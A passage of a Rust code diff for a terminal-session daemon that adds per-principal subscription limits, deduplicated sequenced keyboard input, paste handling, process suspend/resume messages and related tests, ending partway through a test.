@@ -58,15 +58,81 @@ const SUB_RECOVERY_INTERVAL: std::time::Duration = std::time::Duration::from_mil
 const EXIT_CHANNEL_RESERVE: usize = 1;
 static NEXT_ATTACHMENT_ID: AtomicU64 = AtomicU64::new(1);
 
+/// Subscriptions (interactive + observer) one session may hold at once. Each
+/// costs a snapshot render at attach, a bounded channel and per-output
+/// fan-out on this actor, so the bound protects the daemon that owns every PTY.
+pub(crate) const MAX_SUBSCRIPTIONS_PER_SESSION: usize = 32;
+
+/// Subscriptions one REMOTE principal (a paired token) may hold on one
+/// session. A local principal is exempt: the TUI legitimately holds several.
+pub(crate) const MAX_SUBSCRIPTIONS_PER_REMOTE_PRINCIPAL: usize = 8;
+
 /// History lines folded into a warm-attach snapshot (scrollback context).
 /// Shared bound for live snapshots and fork handoff context. Tombstones keep
 /// their smaller forensic tail, but a fork must receive the same context a
 /// fresh warm attach would see.
 pub(crate) const SNAPSHOT_HISTORY_LINES: usize = 2_000;
 
+/// Most `(principal, client_id)` input high-water marks one session keeps.
+/// A principal may attach under any number of ids over a session's life; the
+/// least recently advanced mark is forgotten past this bound, which can at
+/// worst re-type one stale replay from a client that has been gone for the
+/// time it takes 64 other clients to type (a replay older than the client's
+/// 3 s freshness window is never sent anyway).
+const MAX_INPUT_SEQUENCE_CLIENTS: usize = 64;
+
+/// One client's input high-water mark and when it last advanced.
+#[derive(Debug, Clone, Copy)]
+pub(crate) struct InputMark {
+    last: u64,
+    touched: u64,
+}
+
+/// Apply the "advance only forward" rule to one client's mark. Returns
+/// `(advanced, last_applied)`: a `seq` at or below the mark is a duplicate (a
+/// resend whose first copy already landed, or a stale one overtaken by newer
+/// input) and is never typed again, so keystrokes can neither repeat nor be
+/// reordered. A `seq` that skips ahead (the intervening input was refused or
+/// aged out on the client) still advances: the later input is typed in order
+/// and the earlier one is simply never typed.
+fn record_input_sequence(
+    sequences: &mut HashMap<(String, String), InputMark>,
+    principal: &str,
+    client_id: &str,
+    seq: u64,
+) -> (bool, u64) {
+    let key = (principal.to_owned(), client_id.to_owned());
+    let last = sequences.get(&key).map_or(0, |mark| mark.last);
+    if seq <= last {
+        return (false, last);
+    }
+    let touched = sequences
+        .values()
+        .map(|mark| mark.touched)
+        .max()
+        .unwrap_or(0)
+        .saturating_add(1);
+    if !sequences.contains_key(&key) && sequences.len() >= MAX_INPUT_SEQUENCE_CLIENTS {
+        let oldest = sequences
+            .iter()
+            .min_by_key(|(_, mark)| mark.touched)
+            .map(|(key, _)| key.clone());
+        if let Some(oldest) = oldest {
+            sequences.remove(&oldest);
+        }
+    }
+    sequences.insert(key, InputMark { last: seq, touched });
+    (true, seq)
+}
+
 /// The actor's control mailbox.
 pub(crate) enum SessionMsg {
     Attach {
+        /// Who owns the subscription (`thegn_svc::control::LOCAL_PRINCIPAL` or
+        /// `t:<pairing id>`). Subscriptions are keyed on `(principal,
+        /// client_id)`, so a client id is never a capability over another
+        /// principal's attach.
+        principal: String,
         client_id: String,
         kind: AttachKind,
         rows: u16,
@@ -77,14 +143,38 @@ pub(crate) enum SessionMsg {
         history: bool,
         reply: oneshot::Sender<Result<AttachReply, ControlError>>,
     },
+    /// Remove `client_id`'s subscription. `subscription: None` is the explicit
+    /// `sessions.detach` verb (whatever that client holds now); `Some(token)`
+    /// is a closing attach connection, which removes the subscription only if
+    /// it is still the one that connection created — a same-id reconnect has
+    /// replaced it otherwise, and the replacement must stay attached.
     Detach {
+        principal: String,
         client_id: String,
+        subscription: Option<u64>,
     },
+    /// One paste: bracketed and sanitised for the session's CURRENT
+    /// bracketed-paste mode, then written to the PTY as a single buffer.
+    Paste {
+        text: String,
+    },
+    /// A closing attach connection's detach: removes the subscription only
+    /// if `principal`, `client_id` and the server-allocated `attachment_id`
+    /// all still match, so it never reaches another principal's
+    /// subscription or a replacement that reused the client id.
     DetachAttachment {
+        principal: String,
         client_id: String,
         attachment_id: u64,
     },
     Stdin(Vec<u8>),
+    SequencedStdin {
+        principal: String,
+        client_id: String,
+        seq: u64,
+        bytes: Vec<u8>,
+        reply: oneshot::Sender<u64>,
+    },
     Resize {
         rows: u16,
         cols: u16,
@@ -124,7 +214,79 @@ pub(crate) enum SessionMsg {
         spec: RecordSpec,
         reply: oneshot::Sender<Result<RecordStatus, ControlError>>,
     },
+    /// Reap a lease that expired in storage. The actor serializes this check
+    /// with Attach, so a warm interactive reconnect wins if already accepted.
+    ReapExpiredLease {
+        reply: oneshot::Sender<bool>,
+    },
+
+    /// Stop the exact actor-owned PTY process tree without dropping its PTY.
+    Suspend {
+        session_id: String,
+        pid: u32,
+        reply: oneshot::Sender<Result<(), crate::pane_pty::PtyProcessRefusal>>,
+    },
+    /// Continue the same actor-owned PTY process tree after suspension.
+    Resume {
+        session_id: String,
+        pid: u32,
+        reply: oneshot::Sender<Result<(), crate::pane_pty::PtyProcessRefusal>>,
+    },
     Kill,
+}
+
+/// Request reversible suspension through the session actor mailbox.
+#[cfg_attr(
+    not(test),
+    expect(
+        dead_code,
+        reason = "the idle-worktree lane wires this actor entry point"
+    )
+)]
+pub(crate) async fn suspend_session(
+    msg_tx: &mpsc::Sender<SessionMsg>,
+    session_id: String,
+    pid: u32,
+) -> Result<(), crate::pane_pty::PtyProcessRefusal> {
+    let (reply, result) = oneshot::channel();
+    msg_tx
+        .send(SessionMsg::Suspend {
+            session_id,
+            pid,
+            reply,
+        })
+        .await
+        .map_err(|error| crate::pane_pty::PtyProcessRefusal::Failed(error.to_string()))?;
+    result
+        .await
+        .map_err(|error| crate::pane_pty::PtyProcessRefusal::Failed(error.to_string()))?
+}
+
+/// Resume the exact suspended session through its actor mailbox.
+#[cfg_attr(
+    not(test),
+    expect(
+        dead_code,
+        reason = "the idle-worktree lane wires this actor entry point"
+    )
+)]
+pub(crate) async fn resume_session(
+    msg_tx: &mpsc::Sender<SessionMsg>,
+    session_id: String,
+    pid: u32,
+) -> Result<(), crate::pane_pty::PtyProcessRefusal> {
+    let (reply, result) = oneshot::channel();
+    msg_tx
+        .send(SessionMsg::Resume {
+            session_id,
+            pid,
+            reply,
+        })
+        .await
+        .map_err(|error| crate::pane_pty::PtyProcessRefusal::Failed(error.to_string()))?;
+    result
+        .await
+        .map_err(|error| crate::pane_pty::PtyProcessRefusal::Failed(error.to_string()))?
 }
 
 /// Test-only: flood PTY turn counter plus (service, flood turns) samples for the quiet actor.
@@ -170,12 +332,16 @@ pub(crate) struct SessionMeta {
     pub id: String,
     pub worktree: Option<String>,
     pub program: String,
+    /// The session was resolved from an explicit `AgentLaunch` request.
+    pub agent_launch: bool,
     pub cwd: Option<String>,
     pub created_at_ms: i64,
     /// The PTY child's pid, exposed in listings so a same-host compositor can
     /// capture the pane's live cwd/foreground command from `/proc`.
     pub pid: Option<u32>,
     pub forked_from: Option<String>,
+    /// The live session that opened this one (see `OpenSpec::parent_session`).
+    pub parent_session: Option<String>,
 }
 
 impl SessionMeta {
@@ -207,6 +373,7 @@ impl SessionMeta {
             // never carry one.
             honoured: Vec::new(),
             provider_sandbox: None,
+            parent_session: self.parent_session.clone(),
         }
     }
 }
@@ -221,6 +388,7 @@ pub(crate) struct IdleTransition {
 }
 
 struct Subscriber {
+    principal: String,
     client_id: String,
     attachment_id: u64,
     /// Observers are excluded from the interactive busy-count that drives the
@@ -260,6 +428,9 @@ pub(crate) struct SessionActor {
     /// Hold teardown immediately before tombstone insertion in ordering tests.
     #[cfg(test)]
     test_burial_gate: Option<(oneshot::Sender<()>, oneshot::Receiver<()>)>,
+    /// Per-attach input high-water marks. This state lives for the session
+    /// actor and therefore survives socket replacement without global state.
+    input_sequences: HashMap<(String, String), InputMark>,
     events: broadcast::Sender<Arc<EventFrame>>,
     idle_tx: mpsc::UnboundedSender<IdleTransition>,
     sessions: Arc<tokio::sync::Mutex<HashMap<String, super::service::SessionEntry>>>,
@@ -371,7 +542,7 @@ impl SessionActor {
         fork_handoff: Option<std::path::PathBuf>,
         daemon_id: String,
     ) -> Self {
-        let has_agent = is_agent_program(&meta.program, &cfg);
+        let has_agent = meta.agent_launch || is_agent_program(&meta.program, &cfg);
         if has_agent && let Ok(mut live) = live.lock() {
             live.agent = true;
             live.agent_state = Some(PaneAgentState::Idle);
@@ -394,6 +565,7 @@ impl SessionActor {
             test_fairness_observer: None,
             #[cfg(test)]
             test_burial_gate: None,
+            input_sequences: HashMap::new(),
             events,
             idle_tx,
             sessions,
@@ -511,13 +683,32 @@ impl SessionActor {
                     }
                 }
                 msg = msg_rx.recv() => match msg {
-                    Some(SessionMsg::Attach { client_id, kind, rows, cols, history, reply }) => {
-                        let r = self.on_attach(client_id, kind, rows, cols, history);
+                    Some(SessionMsg::Attach { principal, client_id, kind, rows, cols, history, reply }) => {
+                        let r = self.on_attach(principal, client_id, kind, rows, cols, history);
                         let _ = reply.send(r); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                     }
-                    Some(SessionMsg::Detach { client_id }) => self.on_detach(&client_id),
-                    Some(SessionMsg::DetachAttachment { client_id, attachment_id }) => {
-                        self.on_detach_attachment(&client_id, attachment_id)
+                    Some(SessionMsg::DetachAttachment { principal, client_id, attachment_id }) => {
+                        self.on_detach_attachment(&principal, &client_id, attachment_id)
+                    }
+                    Some(SessionMsg::Detach { principal, client_id, subscription }) => {
+                        // Only the EXPLICIT `sessions.detach` verb forgets the
+                        // input mark. A closing attach connection (`Some`) must
+                        // not: the mark is what stops a resend of input whose
+                        // first copy landed but whose ack was lost from being
+                        // typed twice after the reconnect.
+                        if subscription.is_none() {
+                            self.input_sequences
+                                .remove(&(principal.clone(), client_id.clone()));
+                        }
+                        self.on_detach(&principal, &client_id, subscription);
+                    }
+                    Some(SessionMsg::Paste { text }) => {
+                        self.on_input();
+                        let bytes = crate::pane_writer::build_paste_bytes(
+                            &text,
+                            self.emulator.bracketed_paste(),
+                        );
+                        let _ = stdin_tx.send(bytes); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                     }
                     // best-effort: Full (child not reading) or Closed (child's
                     // PTY died) drops the input — `StdinTx` warns once per
@@ -527,6 +718,23 @@ impl SessionActor {
                         let _ = stdin_tx.send(bytes); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                         #[cfg(test)]
                         self.record_fairness_turn("input");
+                    }
+                    Some(SessionMsg::SequencedStdin { principal, client_id, seq, bytes, reply }) => {
+                        let last = self.input_sequences
+                            .get(&(principal.clone(), client_id.clone()))
+                            .map_or(0, |mark| mark.last);
+                        let last = if seq > last && stdin_tx.send(bytes).is_ok() {
+                            self.on_input();
+                            record_input_sequence(
+                                &mut self.input_sequences,
+                                &principal,
+                                &client_id,
+                                seq,
+                            ).1
+                        } else {
+                            last
+                        };
+                        let _ = reply.send(last); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                     }
                     Some(SessionMsg::Resize { rows, cols }) => self.on_resize(rows, cols),
                     Some(SessionMsg::Snapshot { reply }) => {
@@ -569,6 +777,25 @@ impl SessionActor {
                     }
                     Some(SessionMsg::Record { spec, reply }) => {
                         let _ = reply.send(self.on_record(spec)); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
+                    }
+                    Some(SessionMsg::ReapExpiredLease { reply }) => {
+                        let should_reap = !self
+                            .subs
+                            .iter()
+                            .any(|sub| sub.kind == AttachKind::Interactive);
+                        let _ = reply.send(should_reap); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
+                        if should_reap {
+                            break (None, false);
+                        }
+                    }
+
+                    Some(SessionMsg::Suspend { session_id, pid, reply }) => {
+                        let result = Self::on_suspend(self.owned_process(&session_id, pid), pid).await;
+                        let _ = reply.send(result); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
+                    }
+                    Some(SessionMsg::Resume { session_id, pid, reply }) => {
+                        let result = Self::on_resume(self.owned_process(&session_id, pid), pid).await;
+                        let _ = reply.send(result); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                     }
                     Some(SessionMsg::Kill) | None => break (None, false),
                 },
@@ -673,6 +900,17 @@ impl SessionActor {
             let _ = reached.send(());
             let _ = release.await;
         }
+        let exit_result = self
+            .sessions
+            .lock()
+            .await
+            .get(&self.meta.id)
+            .map(|entry| Arc::clone(&entry.exit_result));
+        if let Some(exit_result) = exit_result {
+            *exit_result
+                .lock()
+                .unwrap_or_else(std::sync::PoisonError::into_inner) = Some(exit_code);
+        }
         let tomb = self.build_tombstone(exit_code);
         let final_screen = tomb.final_screen.clone();
         self.tombs
@@ -739,6 +977,35 @@ impl SessionActor {
             }),
         );
         tracing::debug!(target: "thegn::daemon", session = %self.meta.id, code = ?exit_code, "session ended");
+    }
+
+    /// The process owner for `pid`, when it still names this session's child.
+    /// Checked synchronously so the off-runtime signal never borrows the actor
+    /// across an await (the actor is not `Sync`, and its `run` future must stay
+    /// `Send`).
+    fn owned_process(
+        &self,
+        session_id: &str,
+        pid: u32,
+    ) -> Result<crate::pane_pty::PtyProcessOwner, crate::pane_pty::PtyProcessRefusal> {
+        if session_id != self.meta.id || self.meta.pid != Some(pid) {
+            return Err(crate::pane_pty::PtyProcessRefusal::StaleIdentity);
+        }
+        Ok(self.pty.process.clone())
+    }
+
+    async fn on_suspend(
+        process: Result<crate::pane_pty::PtyProcessOwner, crate::pane_pty::PtyProcessRefusal>,
+        pid: u32,
+    ) -> Result<(), crate::pane_pty::PtyProcessRefusal> {
+        process?.suspend_off_runtime(pid).await
+    }
+
+    async fn on_resume(
+        process: Result<crate::pane_pty::PtyProcessOwner, crate::pane_pty::PtyProcessRefusal>,
+        pid: u32,
+    ) -> Result<(), crate::pane_pty::PtyProcessRefusal> {
+        process?.resume_off_runtime(pid).await
     }
 
     /// Send the terminal `SessionExit` frame to every subscriber.
@@ -849,6 +1116,9 @@ impl SessionActor {
         // Output is the busy signal. Fold it now rather than waiting for the
         // tick, so a `Probe` between chunks sees `working` immediately.
         self.activity.note_output(unix_now_secs());
+        // Wakes a subscribed panel topic for this worktree; one relaxed load
+        // when none is.
+        super::views::note_output(self.meta.worktree.as_deref(), self.meta.cwd.as_deref());
         record_last_output(&self.live, now_unix_secs_i64());
         self.observe_activity();
         self.check_matchers(self.history.total_pushed() - pushed_before);
@@ -942,25 +1212,89 @@ impl SessionActor {
         }
     }
 
+    /// Check that `principal`'s attach as `client_id` may be admitted, before
+    /// anything about the session changes. Dead subscribers are pruned first
+    /// (a closed channel is only noticed on the next output chunk, which an
+    /// idle session never produces).
+    fn admit_attach(
+        &mut self,
+        principal: &str,
+        client_id: &str,
+        kind: AttachKind,
+    ) -> Result<(), ControlError> {
+        let before = self.subs.len();
+        self.subs.retain(|s| !s.tx.is_closed());
+        if self.subs.len() != before {
+            self.after_sub_change();
+        }
+        let same_owner = |s: &Subscriber| s.principal == principal && s.client_id == client_id;
+        // A reattach replaces the caller's own subscription of this id; an
+        // observer may never displace an interactive one (it would silently
+        // take the holder's seat and open a relay lease behind its back).
+        if let Some(existing) = self.subs.iter().find(|s| same_owner(s))
+            && kind == AttachKind::Observer
+            && existing.kind == AttachKind::Interactive
+        {
+            return Err(ControlError::Conflict(format!(
+                "client {client_id} already holds an interactive attach; an observer cannot replace it"
+            )));
+        }
+        // What the new subscription adds on top of the one it replaces.
+        let replaces = usize::from(self.subs.iter().any(same_owner));
+        if principal != thegn_svc::control::LOCAL_PRINCIPAL
+            && self.subs.len() - replaces >= MAX_SUBSCRIPTIONS_PER_SESSION
+        {
+            return Err(ControlError::ResourceExhausted(format!(
+                "session {} already has {MAX_SUBSCRIPTIONS_PER_SESSION} attached clients",
+                self.meta.id
+            )));
+        }
+        if principal != thegn_svc::control::LOCAL_PRINCIPAL {
+            let held = self
+                .subs
+                .iter()
+                .filter(|s| s.principal == principal)
+                .count();
+            if held - replaces >= MAX_SUBSCRIPTIONS_PER_REMOTE_PRINCIPAL {
+                return Err(ControlError::ResourceExhausted(format!(
+                    "this pairing already holds {MAX_SUBSCRIPTIONS_PER_REMOTE_PRINCIPAL} attaches on session {}",
+                    self.meta.id
+                )));
+            }
+        }
+        Ok(())
+    }
+
     fn on_attach(
         &mut self,
+        principal: String,
         client_id: String,
         kind: AttachKind,
         rows: u16,
         cols: u16,
         history: bool,
     ) -> Result<AttachReply, ControlError> {
+        self.admit_attach(&principal, &client_id, kind)?;
+        // A re-attach of a subscription this principal already holds is a
+        // reconnect: it never changes the shared terminal's size (R8 O9).
+        let reattach = self
+            .subs
+            .iter()
+            .any(|s| s.principal == principal && s.client_id == client_id);
         // Last interactive writer wins the PTY size; observers never resize.
+        // `0x0` is the wire's `resize=keep`: a client that reconnects after
+        // its old subscription already lapsed asks for no size change.
         if kind == AttachKind::Interactive {
-            self.on_resize(rows, cols);
-        }
-        // A reattach replays scrollback and a full-screen program repaints:
-        // output we asked for, not agent work. And a human attaching is the ack
-        // edge — the same one focusing a tab applies in the compositor. An
-        // observer neither resizes nor solicits a repaint, so stamping the
-        // echo suppressor for it would make genuine agent output inside the
-        // echo window read as solicited and delay `working` (THE-3427).
-        if kind == AttachKind::Interactive {
+            if !reattach && rows > 0 && cols > 0 {
+                self.on_resize(rows, cols);
+            }
+            // A reattach replays scrollback and a full-screen program
+            // repaints: output we asked for, not agent work. And a human
+            // attaching is the ack edge — the same one focusing a tab applies
+            // in the compositor. An OBSERVER is a passive view: it must not
+            // mark output solicited (that would suppress the activity and
+            // attention signals of real agent work for any read token that
+            // re-attaches in a loop) nor ack the session as read.
             self.activity.note_solicited(unix_now_secs());
             self.activity.mark_read();
             self.publish_state();
@@ -969,8 +1303,12 @@ impl SessionActor {
         let (tx, rx) = mpsc::channel(self.sub_cap + EXIT_CHANNEL_RESERVE);
         // Replace a stale subscription from the same client (reconnect).
         let attachment_id = NEXT_ATTACHMENT_ID.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
-        self.subs.retain(|s| s.client_id != client_id);
+        // The replaced one's channel closes, so its connection winds down, and
+        // its later connection-owned detach no longer matches anything.
+        self.subs
+            .retain(|s| !(s.principal == principal && s.client_id == client_id));
         self.subs.push(Subscriber {
+            principal,
             client_id,
             attachment_id,
             kind,
@@ -982,21 +1320,28 @@ impl SessionActor {
             attachment_id,
             snapshot,
             frames: rx,
+            // The connection-owned detach token is the attachment id itself.
+            subscription: Some(attachment_id),
         })
     }
 
-    fn on_detach(&mut self, client_id: &str) {
+    fn on_detach(&mut self, principal: &str, client_id: &str, subscription: Option<u64>) {
         let before = self.subs.len();
-        self.subs.retain(|s| s.client_id != client_id);
+        self.subs.retain(|s| {
+            s.principal != principal
+                || s.client_id != client_id
+                || subscription.is_some_and(|token| token != s.attachment_id)
+        });
         if self.subs.len() != before {
             self.after_sub_change();
         }
     }
 
-    fn on_detach_attachment(&mut self, client_id: &str, attachment_id: u64) {
+    fn on_detach_attachment(&mut self, principal: &str, client_id: &str, attachment_id: u64) {
         let before = self.subs.len();
-        self.subs
-            .retain(|s| s.client_id != client_id || s.attachment_id != attachment_id);
+        self.subs.retain(|s| {
+            s.principal != principal || s.client_id != client_id || s.attachment_id != attachment_id
+        });
         if self.subs.len() != before {
             self.after_sub_change();
         }
@@ -1026,6 +1371,8 @@ impl SessionActor {
             });
         }
         self.prev_interactive = interactive;
+        // The attached count is part of the roster row.
+        let _ = self.events.send(Arc::new(EventFrame::Sessions)); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
     }
 
     fn on_resize(&mut self, rows: u16, cols: u16) {
@@ -1063,6 +1410,8 @@ impl SessionActor {
             live.rows = rows;
             live.cols = cols;
         }
+        // The geometry is part of the roster row; a no-op resize returned early.
+        let _ = self.events.send(Arc::new(EventFrame::Sessions)); // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
     }
 
     /// Serialize the authoritative screen as an ANSI repaint frame at the
@@ -1459,6 +1808,9 @@ impl SessionActor {
                     );
                 }
             }
+            SessionMsg::Suspend { reply, .. } | SessionMsg::Resume { reply, .. } => {
+                let _ = reply.send(Err(crate::pane_pty::PtyProcessRefusal::Exited));
+            }
             _ => {}
         }
     }
@@ -1695,8 +2047,10 @@ fn classify_error_history(
 }
 
 /// Whether a session's launched program can be an agent, by the same rules the
-/// sidebar applies: a recognized `[activity] agent_programs` or configured
-/// `[[agents]]` command.
+/// sidebar applies: a recognized `[activity] agent_programs` program or a
+/// configured `[[agents]]` command. Entry names are handled by the explicit
+/// launch identity carried in `SessionMeta`, so a raw command cannot collide
+/// with an unrelated agent alias.
 pub(crate) fn is_agent_program(program: &str, cfg: &Config) -> bool {
     if program.is_empty() || cfg.tool_command(program).is_some() {
         return false;
@@ -1798,8 +2152,13 @@ pub(crate) fn snapshot_of(
         app_cursor: emu.application_cursor(),
         bracketed_paste: emu.bracketed_paste(),
         modify_other_keys,
+        kitty_keyboard_flags: emu.kitty_flags().bits(),
         mouse,
         sgr_mouse,
+        utf8_mouse: emu.utf8_mouse(),
+        focus_reporting: emu.focus_reporting(),
+        application_keypad: emu.application_keypad(),
+        alternate_scroll: emu.alternate_scroll(),
         title: emu.title().unwrap_or_default(),
         history_tail,
         cells,
@@ -1895,15 +2254,86 @@ mod tests {
     use thegn_core::control_wire::EventFrame;
     use thegn_core::history::feed_bytes_to_history;
 
+    #[test]
+    fn sequenced_input_deduplicates_per_principal_and_client() {
+        let mut sequences = HashMap::new();
+        assert_eq!(
+            record_input_sequence(&mut sequences, "p1", "c1", 1),
+            (true, 1)
+        );
+        assert_eq!(
+            record_input_sequence(&mut sequences, "p1", "c1", 1),
+            (false, 1)
+        );
+        assert_eq!(
+            record_input_sequence(&mut sequences, "p1", "c1", 3),
+            (true, 3)
+        );
+        assert_eq!(
+            record_input_sequence(&mut sequences, "p1", "c1", 2),
+            (false, 3)
+        );
+        assert_eq!(
+            record_input_sequence(&mut sequences, "p2", "c1", 1),
+            (true, 1)
+        );
+        assert_eq!(
+            record_input_sequence(&mut sequences, "p1", "c2", 1),
+            (true, 1)
+        );
+    }
+
+    #[test]
+    fn sequenced_input_never_reorders_and_a_gap_applies_forward() {
+        let mut sequences = HashMap::new();
+        // 4 was refused by a full PTY queue and never typed; 5 arrives next.
+        assert_eq!(
+            record_input_sequence(&mut sequences, "p", "c", 3),
+            (true, 3)
+        );
+        assert_eq!(
+            record_input_sequence(&mut sequences, "p", "c", 5),
+            (true, 5)
+        );
+        // A late resend of 4 is below the mark: acknowledged, never typed, so
+        // it cannot land after 5.
+        assert_eq!(
+            record_input_sequence(&mut sequences, "p", "c", 4),
+            (false, 5)
+        );
+    }
+
+    #[test]
+    fn sequenced_input_marks_are_bounded_and_forget_the_least_recent() {
+        let mut sequences = HashMap::new();
+        for n in 0..(MAX_INPUT_SEQUENCE_CLIENTS + 10) {
+            let client = format!("c{n}");
+            assert!(record_input_sequence(&mut sequences, "p", &client, 1).0);
+        }
+        assert_eq!(sequences.len(), MAX_INPUT_SEQUENCE_CLIENTS);
+        assert!(!sequences.contains_key(&("p".to_owned(), "c0".to_owned())));
+        let newest = format!("c{}", MAX_INPUT_SEQUENCE_CLIENTS + 9);
+        assert!(sequences.contains_key(&("p".to_owned(), newest)));
+        // A client that keeps typing is never the one evicted.
+        assert!(record_input_sequence(&mut sequences, "p", "c10", 2).0);
+        for n in 0..(MAX_INPUT_SEQUENCE_CLIENTS - 1) {
+            record_input_sequence(&mut sequences, "q", &format!("d{n}"), 1);
+        }
+        assert!(sequences.contains_key(&("p".to_owned(), "c10".to_owned())));
+        assert_eq!(sequences.len(), MAX_INPUT_SEQUENCE_CLIENTS);
+    }
+
     fn meta_running(id: &str, program: &str) -> SessionMeta {
         SessionMeta {
             id: id.into(),
             worktree: Some("/wt/a".into()),
             program: program.into(),
+            agent_launch: false,
             cwd: None,
             created_at_ms: 0,
             pid: None,
             forked_from: None,
+            parent_session: None,
         }
     }
 
@@ -1961,8 +2391,165 @@ mod tests {
         harness
     }
 
+    /// A Git command typed into the pane is an event source independent of
+    /// daemon verbs and the control API. The registered linked worktree must be
+    /// refreshed through the PTY output and Git metadata watcher routes.
+    #[tokio::test(flavor = "multi_thread")]
+    #[expect(clippy::disallowed_methods, reason = "isolated live-pane Git fixture")]
+    async fn a_live_pane_checkout_pokes_the_registered_linked_worktree() {
+        use super::super::git_facts_watch::{GitFactsWatch, OnChange};
+        use std::collections::HashSet;
+        use std::sync::{Arc, Mutex as StdMutex};
+        use std::time::{Duration, Instant};
+
+        let tmp = tempfile::tempdir().expect("isolated Git fixture");
+        let main = tmp.path().join("main");
+        std::fs::create_dir_all(&main).expect("main checkout directory");
+        for args in [
+            vec!["init", "-q", "-b", "main"],
+            vec![
+                "-c",
+                "commit.gpgsign=false",
+                "-c",
+                "user.name=thegn",
+                "-c",
+                "user.email=thegn@example.invalid",
+                "commit",
+                "-q",
+                "--allow-empty",
+                "-m",
+                "init",
+            ],
+        ] {
+            let output = thegn_core::util::git_cmd(&main)
+                .args(&args)
+                .output()
+                .expect("fixture Git command starts");
+            assert!(
+                output.status.success(),
+                "git {args:?}: {}",
+                String::from_utf8_lossy(&output.stderr)
+            );
+        }
+        let linked = tmp.path().join("linked");
+        let output = thegn_core::util::git_cmd(&main)
+            .args([
+                "worktree",
+                "add",
+                "-q",
+                "-b",
+                "feature",
+                linked.to_str().unwrap(),
+            ])
+            .output()
+            .expect("linked-worktree fixture starts");
+        assert!(
+            output.status.success(),
+            "git worktree add: {}",
+            String::from_utf8_lossy(&output.stderr)
+        );
+
+        let key = linked.to_string_lossy().into_owned();
+        let seen = Arc::new(StdMutex::new(Vec::new()));
+        let sink = seen.clone();
+        let on_change: OnChange = Arc::new(move |path| {
+            sink.lock().expect("change collector").push(path.to_owned());
+        });
+        let watch = GitFactsWatch::new();
+        watch.reconcile(HashSet::from([key.clone()]), || on_change);
+        watch.wait_for_registration();
+        tokio::time::sleep(Duration::from_millis(300)).await;
+        assert!(
+            seen.lock().expect("change collector").is_empty(),
+            "subscribed idle produces no refresh event"
+        );
+
+        let linked_script_path = linked.to_string_lossy().replace('\'', "'\\''");
+        // The pane stays live (`exec cat`, like every other actor test) until the
+        // explicit Kill below: a pane that ends on its own after a fixed sleep
+        // closes the mailbox, and the teardown `send` raced that exit.
+        let script = format!(
+            "printf 'pane-checkout-started\\n'; git -C '{linked_script_path}' checkout -q -b pane-checkout; exec cat"
+        );
+        let BuiltActor {
+            mut actor,
+            pane_rx,
+            msg_rx,
+            harness,
+        } = build_actor_cfg(&script, None, "sh", Config::default());
+        actor.meta.worktree = Some(key.clone());
+        let mut feed = harness.feed;
+        tokio::spawn(actor.run(pane_rx, msg_rx));
+
+        tokio::time::timeout(Duration::from_secs(15), async {
+            loop {
+                if seen
+                    .lock()
+                    .expect("change collector")
+                    .iter()
+                    .any(|path| path == &key)
+                {
+                    break;
+                }
+                tokio::time::sleep(Duration::from_millis(20)).await;
+            }
+        })
+        .await
+        .expect("the live-pane checkout pokes its registered linked worktree");
+        let output = thegn_core::util::git_cmd(&linked)
+            .args(["branch", "--show-current"])
+            .output()
+            .expect("read linked checkout branch");
+        assert!(output.status.success());
+        assert_eq!(
+            String::from_utf8_lossy(&output.stdout).trim(),
+            "pane-checkout"
+        );
+
+        watch.reconcile(HashSet::new(), || unreachable!("last subscriber left"));
+        let deadline = Instant::now() + Duration::from_secs(5);
+        while watch.thread_alive() && Instant::now() < deadline {
+            tokio::time::sleep(Duration::from_millis(20)).await;
+        }
+        assert!(
+            !watch.thread_alive(),
+            "the final unsubscribe releases watcher interest"
+        );
+
+        harness
+            .msg_tx
+            .send(SessionMsg::Kill)
+            .await
+            .expect("live pane accepts teardown");
+        tokio::time::timeout(Duration::from_secs(5), async {
+            loop {
+                if matches!(feed.recv().await, Ok(frame) if matches!(frame.as_ref(), EventFrame::SessionExit { session, .. } if session == "s1")) {
+                    break;
+                }
+            }
+        })
+        .await
+        .expect("live pane actor tears down");
+    }
+
     fn build_actor_cfg(
         script: &str,
+        sub_cap: Option<usize>,
+        program: &str,
+        cfg: Config,
+    ) -> BuiltActor {
+        build_actor_argv(
+            &["/bin/sh".into(), "-c".into(), script.into()],
+            sub_cap,
+            program,
+            cfg,
+        )
+    }
+
+    /// Like `build_actor_cfg`, but the PTY runs `argv` directly, so a test can
+    /// launch a non-shell transport.
+    fn build_actor_argv(
+        argv: &[String],
         sub_cap: Option<usize>,
         program: &str,
         cfg: Config,
@@ -1970,7 +2557,7 @@ mod tests {
         let (pane_tx, pane_rx) = mpsc::channel(256);
         let pty = crate::pane_pty::open_pty(
             0,
-            &["/bin/sh".into(), "-c".into(), script.into()],
+            argv,
             None,
             &[],
             24,
@@ -1978,6 +2565,7 @@ mod tests {
             pane_tx.clone(),
             None,
             None, // no grid in the daemon — no off-thread feed sink
+            None,
         )
         .expect("open pty");
         let (events, _keep) = broadcast::channel(64);
@@ -2042,6 +2630,146 @@ mod tests {
         assert_eq!(live.agent_state, Some(PaneAgentState::Idle));
     }
 
+    #[tokio::test]
+    async fn actor_mailbox_suspend_resume_preserves_live_shell_and_rejects_stale_identity() {
+        if !cfg!(target_os = "linux") {
+            return;
+        }
+        let mut built = build_actor_cfg(
+            "printf 'shell-sentinel\\n'; while :; do sleep 1; done",
+            None,
+            "sh",
+            Config::default(),
+        );
+        let pid = built.actor.pty.pid.expect("test shell pid");
+        built.actor.meta.pid = Some(pid);
+        let session_id = built.actor.meta.id.clone();
+        let h = built.harness;
+        tokio::spawn(built.actor.run(built.pane_rx, built.msg_rx));
+
+        let tail = async {
+            loop {
+                let (reply, result) = oneshot::channel();
+                h.msg_tx
+                    .send(SessionMsg::HistoryTail { reply })
+                    .await
+                    .expect("history request");
+                if result
+                    .await
+                    .expect("history reply")
+                    .contains("shell-sentinel")
+                {
+                    break;
+                }
+                tokio::time::sleep(std::time::Duration::from_millis(10)).await;
+            }
+        };
